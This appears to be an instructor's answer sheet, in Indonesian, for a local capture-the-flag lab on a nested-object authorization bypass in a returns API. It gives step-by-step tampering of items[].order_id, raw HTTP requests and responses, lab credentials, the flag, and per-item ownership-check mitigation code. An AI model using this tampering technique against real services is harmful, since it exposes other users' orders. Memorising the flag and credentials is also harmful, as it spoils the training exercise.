@@ -1,0 +1,103 @@
+================================================================================
+POC LAB 4 — RANTAI LOGIKA: NESTED OBJECT (BULK JSON TAMPERING)
+================================================================================
+Tingkat Kesulitan : Sulit / Advanced
+Poin Dasar        : 500 Poin
+Target Endpoint   : POST /api/v1/returns
+Content-Type      : application/json
+Tipe Kerentanan   : Nested Object Level Authorization Bypass
+Status Akses      : DOKUMEN INTERNAL INSTRUKTUR / GURU (OFFLINE ONLY)
+================================================================================
+
+[1. PENJELASAN KERENTANAN]
+Fitur pengembalian barang (returns) menerima payload JSON yang terdiri dari
+dua level:
+1. Objek Induk (Root Object): Berisi `order_id` utama dan `reason`.
+2. Objek Bersarang (Nested Array): Berisi array `items[]` yang masing-masing
+   memiliki `order_id` dan `sku`.
+
+Backend melakukan validasi otorisasi HANYA pada objek induk:
+`SELECT * FROM orders WHERE id = payload['order_id'] AND user_id = current_user`
+Jika user adalah pemilik pesanan induk, request dinyatakan VALID.
+
+Namun celah fatal terjadi pada perulangan (loop) array `items[]`:
+Server langsung mengambil detail setiap item berdasarkan `item['order_id']`
+TANPA memeriksa apakah item tersebut juga milik user yang sama!
+
+[2. LANGKAH-LANGKAH EKSPLOITASI (POC)]
+1. Buka browser lewat Mini Repeater (port 8081).
+2. Login sebagai `budi / nusa2026`.
+3. Buka menu 'Pengembalian' (http://127.0.0.1:8081/pengembalian).
+4. Pilih pesanan yang sah milik Budi (misal: pesanan #1002).
+5. Masukkan alasan retur, misal: "barang cacat pabrik", lalu klik 'Kirim Pengajuan'.
+6. Buka tab 'History' di Mini Repeater, cari request:
+   POST /api/v1/returns
+7. Klik 'Kirim ke Repeater'.
+8. Perhatikan body JSON asli:
+   {
+     "order_id": 1002,
+     "reason": "barang cacat pabrik",
+     "items": [
+       {"order_id": 1002, "sku": "EAR-TWS-01"}
+     ]
+   }
+9. Manipulasi HANYA pada bagian nested array `items[0].order_id`:
+   Ubah menjadi 1004 (pesanan milik korban Rina), sedangkan `order_id` induk
+   tetap 1002 agar lolos validasi otorisasi awal:
+   {
+     "order_id": 1002,
+     "reason": "barang cacat pabrik",
+     "items": [
+       {"order_id": 1004, "sku": "default"}
+     ]
+   }
+10. Klik 'Send' di Repeater.
+11. Amati respons JSON:
+    Server memproses retur dan mengekspos field `catatan_gudang` dari pesanan 1004:
+    "catatan_gudang": "Verifikasi retur gudang VIP: FLAG{items_nested_tanpa_owner}"
+
+[3. RAW HTTP REQUEST & RESPONSE]
+--- REQUEST ---
+POST /api/v1/returns HTTP/1.1
+Host: 127.0.0.1:9000
+Content-Type: application/json
+Cookie: session=<session_budi>
+
+{
+  "order_id": 1002,
+  "reason": "audit klaim garansi",
+  "items": [
+    {
+      "order_id": 1004,
+      "sku": "default"
+    }
+  ]
+}
+
+--- RESPONSE (HTTP/1.1 200 OK) ---
+Content-Type: application/json
+
+{
+  "status": "submitted",
+  "return_order": 1002,
+  "items": [
+    {
+      "order_id": 1004,
+      "status": "retur_diterima",
+      "catatan_gudang": "Verifikasi retur gudang VIP: FLAG{items_nested_tanpa_owner}"
+    }
+  ]
+}
+
+[4. FLAG & VERIFIKASI]
+Flag : FLAG{items_nested_tanpa_owner}
+Submit di : Portal Peserta (port 5000) -> Menu Akun / Submit Flag -> LAB 4
+
+[5. REKOMENDASI PERBAIKAN (MITIGASI)]
+- Jangan hanya memvalidasi objek root/induk pada request yang memuat array data.
+- Lakukan validasi otorisasi menyeluruh pada setiap elemen anak di dalam array:
+  for item in payload.get("items", []):
+      check_item = db.execute("SELECT user_id FROM orders WHERE id=?", (item["order_id"],)).fetchone()
+      if not check_item or check_item["user_id"] != current_user["id"]:
+          abort(403, "Otorisasi ditolak: Item tidak sah milik akun Anda")
+================================================================================
